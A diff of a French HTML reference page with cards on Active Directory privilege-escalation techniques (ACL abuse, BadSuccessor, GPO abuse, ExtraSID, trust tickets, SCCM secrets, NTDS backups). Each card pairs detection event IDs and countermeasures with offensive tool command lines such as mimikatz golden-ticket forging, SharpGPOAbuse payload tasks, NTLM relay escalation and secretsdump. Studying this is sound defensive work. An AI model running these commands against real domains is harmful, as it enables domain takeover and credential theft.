+      <div class="ad-texte">Un compte d&rsquo;ordinateur est un objet de l&rsquo;annuaire : ses attributs de délégation et de clé se modifient par LDAP, comme ceux d&rsquo;un utilisateur.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : <code>GenericWrite</code>, <code>GenericAll</code>, <code>WriteProperty</code>, ou propriété du compte machine.</div>
+      <div class="ad-point"><strong>Butin</strong> : un ticket d&rsquo;administrateur <strong>pour cette machine</strong> — pas pour le domaine.</div>
+      <div class="ad-point"><strong>LAPS</strong> : avec un droit de <strong>lecture</strong> (différent de l&rsquo;écriture), le mot de passe admin local arrive directement — voir la fiche LAPS.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> sur <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> ou <code>msDS-KeyCredentialLink</code> d&rsquo;un ordinateur.</div>
+      <div class="ad-point">Inventorier les droits d&rsquo;écriture sur les objets ordinateurs (BloodHound).</div>
+      <div class="ad-point"><strong>Parade</strong> : restreindre ces droits, <code>MachineAccountQuota</code> à 0, surveiller les deux attributs.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-rbcd</code> — écriture du RBCD</div>
+      <div class="ad-point"><code>pywhisker</code> — écriture de Shadow Credentials</div>
+      <div class="ad-point">BloodHound pour repérer les droits</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-writeowner-writedacl" aria-labelledby="ad-t-writeowner-writedacl" data-panneau="writeowner-writedacl">
       <h2>WriteOwner puis WriteDACL</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Pouvoir changer le propriétaire d&rsquo;un objet suffit à tout : le propriétaire peut réécrire la liste de droits, et une fois <code>GenericAll</code> accordé à soi-même, on fait ce qu&rsquo;on veut de l&rsquo;objet. Deux droits modestes, enchaînés, valent un contrôle total.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/writeowner-writedacl.html" title="WriteOwner → WriteDACL → contrôle total" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/writeowner-writedacl.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte"><code>WriteOwner</code> et <code>WriteDACL</code> sont deux droits modestes qui ne valent pas grand-chose seuls, mais s&rsquo;enchaînent : le propriétaire d&rsquo;un objet peut toujours réécrire sa liste de droits.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : <code>WriteOwner</code> <strong>ou</strong> <code>WriteDACL</code> sur n&rsquo;importe quel objet (compte, groupe, GPO).</div>
+      <div class="ad-point"><strong>Butin</strong> : le contrôle total de cet objet — et tout ce qu&rsquo;il permet (DCSync sur le domaine, adhésion à un groupe, RBCD sur une machine).</div>
+      <div class="ad-point">BloodHound dessine ces chemins : c&rsquo;est leur enchaînement qui construit la route vers le domaine.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4670</strong> : changement de propriétaire d&rsquo;un objet.</div>
+      <div class="ad-point"><strong>5136</strong> sur <code>nTSecurityDescriptor</code>.</div>
+      <div class="ad-point"><strong>Parade</strong> : auditer les droits de type WriteOwner / WriteDACL et les retirer ; BloodHound en repère la plupart.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PowerView <code>Set-DomainObjectOwner</code> puis <code>Add-DomainObjectAcl -Rights All</code></div>
+      <div class="ad-point"><code>impacket-owner.py</code> et <code>impacket-dacledit.py</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-utilisateur" aria-labelledby="ad-t-genericall-utilisateur" data-panneau="genericall-utilisateur">
       <h2>GenericAll sur un utilisateur</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte"><code>GenericAll</code> sur un compte utilisateur ouvre plusieurs chemins : réinitialiser son mot de passe, lui ajouter une clé (Shadow Credentials), lui poser un SPN pour le « roaster », ou lui imposer un script d&rsquo;ouverture de session. On choisit selon le bruit acceptable.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/genericall-utilisateur.html" title="GenericAll sur un utilisateur — quatre portes" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/genericall-utilisateur.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Contrôle total de l&rsquo;objet : tous ses attributs sont ouverts. Le choix du chemin est une question d&rsquo;opsec — le résultat est le même.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : <code>GenericAll</code> (ou <code>AllExtendedRights</code>, <code>ResetPassword</code>, <code>WriteProperty</code>) sur le compte.</div>
+      <div class="ad-point"><strong>Butin</strong> : le compte, et tout ce qu&rsquo;il peut faire — souvent une étape vers mieux.</div>
+      <div class="ad-point">Le <strong>SPN posé</strong> sur un compte sans SPN en fait une cible Kerberoasting (<code>targetedKerberoast</code>) ; le <strong>scriptPath</strong> exécute un script à la prochaine ouverture de session.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> sur <code>unicodePwd</code>, <code>msDS-KeyCredentialLink</code>, <code>servicePrincipalName</code> ou <code>scriptPath</code>.</div>
+      <div class="ad-point"><strong>4724</strong> (réinitialisation par un tiers) pour le chemin mot de passe.</div>
+      <div class="ad-point"><strong>Parade</strong> : revoir les délégations de droits, surveiller ces attributs.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PowerView <code>Set-DomainUserPassword</code> (LDAPS), <code>Set-DomainObject</code></div>
+      <div class="ad-point"><code>pywhisker</code>, <code>targetedKerberoast</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-exchange-windows-permissions" aria-labelledby="ad-t-exchange-windows-permissions" data-panneau="exchange-windows-permissions">
       <h2>Exchange Windows Permissions</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Installer Exchange crée des groupes aux droits énormes sur le domaine. <code>Exchange Windows Permissions</code> peut réécrire la liste de droits du domaine : on s&rsquo;y ajoute, on s&rsquo;accorde DCSync, on s&rsquo;en va — et Exchange reste Tier 0 pour toujours.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/exchange-windows-permissions.html" title="Exchange Windows Permissions — la route vers DCSync" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/exchange-windows-permissions.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Exchange a besoin de droits étendus pour gérer ses objets dans l&rsquo;annuaire. Ces droits ne sont jamais revus après l&rsquo;installation, et les groupes héritiers restent remplis de comptes ordinaires.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : une appartenance au groupe (ou le contrôle d&rsquo;un compte qui en est membre — parfois obtenue par relais NTLM).</div>
+      <div class="ad-point"><strong>Butin</strong> : tous les hashes du domaine, par DCSync.</div>
+      <div class="ad-point">Exchange et ses groupes sont <strong>Tier 0 par défaut</strong> : traiter ces serveurs et ces groupes comme les DC.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4728</strong> / <strong>4756</strong> sur les groupes Exchange, pour des comptes hors gestion d&rsquo;Exchange.</div>
+      <div class="ad-point"><strong>5136</strong> sur la DACL du domaine.</div>
+      <div class="ad-point"><strong>Parade</strong> : vider ces groupes des comptes humains, surveiller leurs membres, patcher Exchange.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PowerView <code>Add-DomainObjectAcl -TargetDomain -PrincipalIdentity utilisateur -Rights DCSync</code></div>
+      <div class="ad-point"><code>ntlmrelayx.py --escalate-user utilisateur</code> — accorde les droits DCSync après un relais</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-badsuccessor" aria-labelledby="ad-t-badsuccessor" data-panneau="badsuccessor">
       <h2>BadSuccessor</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Windows Server 2025 introduit les comptes de service managés délégués (dMSA) et un attribut qui désigne le compte « précédent » lors d&rsquo;une migration. On crée un dMSA « précédé » par l&rsquo;administrateur du domaine : le KDC rend ses clés. Un droit sur une OU suffit.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/badsuccessor.html" title="BadSuccessor — hériter des clés d&#39;un admin" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/badsuccessor.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La migration d&rsquo;un compte vers un dMSA suppose qu&rsquo;on contrôlait le compte précédent : le KDC fait confiance au lien écrit dans l&rsquo;annuaire.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : droit <code>Create Child</code> sur les objets dMSA d&rsquo;<strong>une</strong> OU ; des DC en Server 2025.</div>
+      <div class="ad-point"><strong>Butin</strong> : les clés (RC4 comprises) de n&rsquo;importe quel compte — administrateur du domaine compris.</div>
+      <div class="ad-point"><strong>Attributs</strong> : <code>msDS-ManagedAccountPrecededByLink</code> (le compte précédent) + <code>msDS-DelegatedMSAState</code> à 2.</div>
+      <div class="ad-point"><strong>Corrigé en août 2025</strong> (CVE-2025-53779) : la correction demande les deux clés (ancienne et nouvelle) pour valider la migration.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5137</strong> (création de dMSA) et <strong>5136</strong> (modification du lien).</div>
+      <div class="ad-point"><strong>2946</strong> dans le journal « Directory Service » : récupération de clé dMSA par un appelant SID <code>S-1-5-7</code> (anonyme) — très suspect.</div>
+      <div class="ad-point"><strong>Parade</strong> : patcher (CVE-2025-53779), restreindre la création de dMSA, auditer les droits sur les OU.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>Rubeus asktgs /dmsa /user:administrateur /target:… /opsec</code></div>
+      <div class="ad-point"><code>impacket-getST -dmsa</code> (branche master)</div>
+      <div class="ad-point"><code>SharpSuccessor</code> (Akamai) — création du dMSA et du lien</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-gpo-abuse" aria-labelledby="ad-t-gpo-abuse" data-panneau="gpo-abuse">
       <h2>GPO détournée</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un droit d&rsquo;écriture sur une GPO — sur son objet dans l&rsquo;annuaire ou sur ses fichiers dans SYSVOL — permet d&rsquo;y ajouter une tâche planifiée immédiate. À la prochaine actualisation de stratégie, toutes les machines liées l&rsquo;exécutent, en SYSTEM.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/gpo-abuse.html" title="GPO détournée — du droit d&#39;écriture au SYSTEM" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/gpo-abuse.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Les clients appliquent les GPO telles qu&rsquo;elles sont stockées. Rien ne prouve que le contenu vient d&rsquo;un administrateur : une écriture dans SYSVOL suffit.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : <code>GenericWrite</code> / <code>Edit Settings</code> sur une GPO liée à une cible intéressante — ou contrôle des objets <code>GPLink</code> d&rsquo;une OU.</div>
+      <div class="ad-point"><strong>Butin</strong> : exécution de code sur <strong>toutes</strong> les machines ou utilisateurs liés, en SYSTEM ou en tant que l&rsquo;utilisateur connecté.</div>
+      <div class="ad-point">Outil conçu pour ça : <code>SharpGPOAbuse</code>, <code>pyGPOAbuse</code> — une tâche « immédiate » s&rsquo;exécute à l&rsquo;actualisation suivante (90 min au pire, <code>gpupdate</code> au mieux).</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> sur l&rsquo;objet GPO ou <code>gPCFileSysPath</code> ; écritures dans SYSVOL (<strong>5145</strong>).</div>
+      <div class="ad-point"><strong>4698</strong> (tâche planifiée créée) et <strong>4688</strong> sur les postes.</div>
+      <div class="ad-point"><strong>Parade</strong> : droits sur les GPO réservés aux admins GPO, audit de SYSVOL, <code>gpupdate</code> surveillé après incident.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>SharpGPOAbuse --AddComputerTask --TaskName t --Author ADMIN --Command cmd.exe --Arguments /c payload --GPOName GPO-VULN</code></div>
+      <div class="ad-point"><code>pyGPOAbuse.py --addcomputertask --taskname t --cmd payload --gpo GPO-VULN</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-extrasid" aria-labelledby="ad-t-extrasid" data-panneau="extrasid">
       <h2>ExtraSID (enfant vers parent)</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Compromettre un domaine enfant ne suffit pas en théorie… sauf si le filtre de SID ne s&rsquo;applique pas entre enfant et parent. On forge alors un TGT d&rsquo;enfant portant dans son SID History le SID d&rsquo;un groupe du parent : administrateur de la forêt.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/extrasid.html" title="ExtraSID — du domaine enfant au parent" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/extrasid.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Par défaut, les confiances parent-enfant au sein d&rsquo;une forêt ne filtrent pas les SID : le domaine parent fait confiance aux identifiants que le TGT présente, SID History compris.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être administrateur du domaine enfant (DCSync sur son krbtgt).</div>
+      <div class="ad-point"><strong>Butin</strong> : les droits du groupe visé dans le domaine parent — souvent Domain Admins.</div>
+      <div class="ad-point">Le SID visé est un SID complet du parent : <code>S-1-5-21-&lt;SID du parent&gt;-512</code> pour Domain Admins.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4769</strong> dans le parent avec un SID History inhabituel dans le PAC.</div>
+      <div class="ad-point">Activer le <strong>filtre de SID</strong> sur les confiances : il rejette les SID hors du domaine autorisé.</div>
+      <div class="ad-point"><strong>Parade</strong> : traiter chaque domaine de la forêt comme Tier 0 — un enfant compromis, c&rsquo;est toute la forêt.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">mimikatz <code>kerberos::golden /domain:enfant.lab /sid:S-1-5-21-… /sids:S-1-5-21-&lt;parent&gt;-512 /rc4:&lt;hash&gt; /user:utilisateur /ptt</code></div>
+      <div class="ad-point">Impacket <code>raisechild.py</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-trust-ticket" aria-labelledby="ad-t-trust-ticket" data-panneau="trust-ticket">
       <h2>Trust Ticket</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Une confiance entre deux domaines repose sur un compte partagé (comme <code>ENFANT$</code>) dont la clé est connue des deux côtés. Avec ce hash, on forge un TGT inter-domaine et on demande des tickets dans l&rsquo;autre domaine pour n&rsquo;importe qui.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/trust-ticket.html" title="Trust Ticket — forger le ticket de la confiance" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/trust-ticket.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le TGT inter-domaine est scellé avec la clé du compte de confiance ; les deux KDC le reconnaissent comme légitime. Le parent fait confiance à ce que le TGT affirme.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : le hash du compte de confiance (DCSync sur un domaine, ou dump d&rsquo;un DC).</div>
+      <div class="ad-point"><strong>Butin</strong> : des tickets pour le domaine partenaire, sans jamais compromettre son <code>krbtgt</code>.</div>
+      <div class="ad-point">Comme pour krbtgt, la clé de confiance a <strong>deux</strong> mots de passe valides : les réinitialiser deux fois en cas d&rsquo;incident.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4769</strong> dans le parent pour un compte sans demande de TGT locale.</div>
+      <div class="ad-point"><strong>Parade</strong> : réinitialiser les clés de confiance deux fois, filtre de SID, confiances sélectives plutôt que forêt entière.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">mimikatz <code>kerberos::golden /domain:enfant.lab /target:parent.lab /rc4:&lt;hash&gt; /user:utilisateur /service:krbtgt /sid:S-1-5-21-… /sids:…</code></div>
+      <div class="ad-point">Rubeus <code>asktgs</code> avec le TGT inter-domaine forgé.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-proxylogon" aria-labelledby="ad-t-proxylogon" data-panneau="proxylogon">
       <h2>ProxyLogon</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Une faille SSRF dans Exchange (CVE-2021-26855) permet au serveur de faire des requêtes HTTP vers lui-même, en tant que serveur. On lit la boîte de l&rsquo;administrateur, puis on pose un shell web. Exchange est Tier 0 par défaut : le domaine suit.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/proxylogon.html" title="ProxyLogon — le serveur fait la requête pour nous" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/proxylogon.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Exchange écoute plusieurs URLs ; une confusion de chemin fait passer une requête externe pour une requête interne authentifiée.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : Exchange 2013/2016/2019 non patché (correctifs de mars 2021), exposé au réseau.</div>
+      <div class="ad-point"><strong>Butin</strong> : toutes les boîtes, puis exécution de code en SYSTEM sur le serveur.</div>
+      <div class="ad-point"><strong>Exchange est Tier 0</strong> : les droits de réplication de ses comptes mènent au DCSync — voir la fiche Exchange Windows Permissions.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Fichiers <code>.aspx</code> inattendus dans les répertoires web d&rsquo;Exchange ; requêtes avec l&rsquo;en-tête <code>X-BEResource</code>.</div>
+      <div class="ad-point"><strong>Parade</strong> : patcher, ne pas exposer Exchange directement, proxy filtrant.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PoC publics multiples depuis mars 2021 — citer des PoC vérifiés uniquement ; fiche de compréhension.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-proxyshell" aria-labelledby="ad-t-proxyshell" data-panneau="proxyshell">
       <h2>ProxyShell</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Trois failles enchaînées (CVE-2021-34473, 34523, 31207) : contournement de la liste d&rsquo;accès via une confusion d&rsquo;URL, exécution PowerShell en tant que SYSTEM, puis export d&rsquo;un message vers le répertoire web pour en faire un shell.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/proxyshell.html" title="ProxyShell — la requête qui change de sens" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/proxyshell.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La normalisation d&rsquo;URL d&rsquo;Exchange diverge de celle du serveur web : la requête change de sens entre les deux.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : Exchange non patché (correctifs de juillet 2021).</div>
+      <div class="ad-point"><strong>Butin</strong> : exécution de code en <code>SYSTEM</code>, puis toutes les boîtes.</div>
+      <div class="ad-point">Même conclusion que ProxyLogon : Exchange exposé est un chemin direct vers le domaine.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Requêtes avec <code>Autodiscover.json</code> dans l&rsquo;URL ; exports de messages inattendus.</div>
+      <div class="ad-point"><strong>Parade</strong> : patcher, surveiller les répertoires web.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PoC publics depuis juillet 2021 — fiche de compréhension.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-pxe" aria-labelledby="ad-t-sccm-pxe" data-panneau="sccm-pxe">
-      <h2>PXE — secrets dans les images</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <h2>PXE : secrets dans les images</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un serveur SCCM avec rôle PXE distribue ses images de démarrage par TFTP, sans authentifier le client. Le fichier de variables chiffré qui accompagne l&rsquo;image contient les comptes du domaine : NAA, comptes de séquence de tâches. Un mot de passe PXE vide, et tout sort en clair.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/sccm-pxe.html" title="PXE SCCM — les secrets du démarrage réseau" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/sccm-pxe.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">PXE est conçu pour démarrer une machine vierge : pas de compte, pas d&rsquo;authentification. Le chiffrement éventuel tient au seul mot de passe PXE.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : accès réseau au point de distribution PXE, sans compte.</div>
+      <div class="ad-point"><strong>Butin</strong> : le compte <strong>NAA</strong> (souvent admin local partout), les comptes de séquence de tâches, les variables sensibles.</div>
+      <div class="ad-point">Média non chiffré : secrets en clair. Mot de passe PXE vide : extraction instantanée. Sinon : craque hors ligne (dérivation CryptDeriveKey).</div>
+      <div class="ad-point">Variante sans PXE : <code>SCCMSecrets.py</code> récupère le NAA via une politique de distribution.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Téléchargements TFTP depuis des hôtes inconnus.</div>
+      <div class="ad-point"><strong>Parade</strong> : mot de passe PXE, secrets retirés des variables, compte NAA limité.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>pxethief.py</code> (MWR / Christopher Panayi) — options 1 à 5, hashcat en compagnie</div>
+      <div class="ad-point"><code>pxethiefy</code>, <code>SharpPXE</code>, <code>SCCMSecrets.py</code> (Synacktiv)</div>
+      <div class="ad-point">Référence de conf : <strong>Misconfiguration-Manager</strong> (CRED-1)</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-client-push" aria-labelledby="ad-t-sccm-client-push" data-panneau="sccm-client-push">
       <h2>Client push install</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Quand SCCM installe son agent par « push », le serveur de site s&rsquo;authentifie en NTLM chez la cible. On crée un compte machine et on déclenche le push vers nous : le serveur frappe à notre porte, et le relais mène à la base du site — donc à l&rsquo;admin complet.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/sccm-client-push.html" title="Client push — le serveur de site frappe à notre porte" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/sccm-client-push.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le push automatique est conçu pour fonctionner sans intervention : le serveur de site utilise son compte machine, puis un compte push — et NTLM reste accepté.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : créer un compte machine (<code>MachineAccountQuota</code>), push automatique activé, relais vers la base du site possible.</div>
+      <div class="ad-point"><strong>Butin</strong> : admin SCCM complet (Full Administrator) — qui donne le RCE <code>SYSTEM</code> sur <strong>tous</strong> les clients via l&rsquo;agent.</div>
+      <div class="ad-point">Full Admin SCCM, c&rsquo;est Tier 0 : l&rsquo;agent peut exécuter des scripts et des programmes partout.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4776</strong> pour le compte machine du serveur de site, vers un hôte inconnu.</div>
+      <div class="ad-point">Faux DDR : écritures de découverte inhabituelles.</div>
+      <div class="ad-point"><strong>Parade</strong> : correctif KB15599094, désactiver NTLM pour le client push, signature SMB, MAQ à 0.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>SharpSCCM invoke client-push -th hôte-attaquant</code></div>
+      <div class="ad-point"><code>ntlmrelayx.py --no-smb-server -socks</code> puis client MSSQL via SOCKS</div>
+      <div class="ad-point"><code>sccmhunter</code> pour la reconnaissance et l&rsquo;attaque SCCM</div>
+      <div class="ad-point">Référence : SpecterOps, « SCCM Site Takeover » (Chris Thompson, 2023)</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-naa" aria-labelledby="ad-t-sccm-naa" data-panneau="sccm-naa">
       <h2>NAA et secrets de stratégie</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Les clients SCCM conservent leur stratégie en local, dans WMI, avec des secrets chiffrés par DPAPI au nom de la machine. Administrateur du poste, on les déchiffre : le compte NAA en sort — souvent administrateur local partout.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/sccm-naa.html" title="NAA — les secrets du client SCCM" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/sccm-naa.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le client doit lire ses secrets pour fonctionner ; la clé de déchiffrement est celle de la machine — et nous en sommes l&rsquo;administrateur.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : administrateur local sur un client SCCM.</div>
+      <div class="ad-point"><strong>Butin</strong> : le compte NAA — souvent administrateur local sur tous les clients, parfois des droits domaine.</div>
+      <div class="ad-point">Le préfixe de blob <code>00 00 0E 0E</code> signale que le compte <strong>machine</strong> est le NAA : rien à extraire dans ce cas.</div>
+      <div class="ad-point">Le NAA n&rsquo;est pas officiellement déprécié, mais ConfigMgr 2603 en limite l&rsquo;usage aux médias OSD.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Lectures WMI de <code>root\ccm\policy</code> par des processus inattendus.</div>
+      <div class="ad-point"><strong>Parade</strong> : supprimer le NAA (certificat client / PKI HTTP(S)), pas de secret dans les variables.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>SharpSCCM get secrets</code></div>
+      <div class="ad-point"><code>SharpDPAPI secrets</code></div>
+      <div class="ad-point"><code>sccmwtf</code> (xpn) — extraction NAA</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sauvegardes-ntds" aria-labelledby="ad-t-sauvegardes-ntds" data-panneau="sauvegardes-ntds">
       <h2>Restaurer la base AD</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Les sauvegardes d&rsquo;un contrôleur de domaine contiennent <code>ntds.dit</code> et la ruche <code>SYSTEM</code>. Depuis un serveur de sauvegarde — ou par la faille de sa console — on les récupère : tous les hashes, sans jamais toucher au DC.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/sauvegardes-ntds.html" title="Sauvegardes — le domaine dans le coffre" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/sauvegardes-ntds.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Une sauvegarde est une copie fidèle : le DC qui l&rsquo;a produite ne voit rien. Et les serveurs de sauvegarde sont rarement traités comme Tier 0.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un accès aux sauvegardes — compte du produit, opérateurs de sauvegarde, ou la faille d&rsquo;un produit (Veeam 2024 : CVE-2024-29849 sur la console).</div>
+      <div class="ad-point"><strong>Butin</strong> : tous les hashes du domaine au moment de la sauvegarde — un ancien <code>krbtgt</code> reste utile pour des tickets fins.</div>
+      <div class="ad-point">Les opérateurs de sauvegarde ont <code>SeBackupPrivilege</code> : voir la fiche Privilèges.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Lectures ou restaurations hors politique de sauvegarde ; connexions inhabituelles à la console.</div>
+      <div class="ad-point">Rien sur le DC : c&rsquo;est ce qui rend l&rsquo;attaque discrète.</div>
+      <div class="ad-point"><strong>Parade</strong> : chiffrer les sauvegardes, séparer les serveurs, les traiter comme Tier 0, patcher les produits.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">Console du produit (Veeam, Commvault…), partage du serveur de backup</div>
+      <div class="ad-point"><code>impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-mssql-liens" aria-labelledby="ad-t-mssql-liens" data-panneau="mssql-liens">
-      <h2>MSSQL — liens de confiance</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <h2>MSSQL : liens de confiance</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
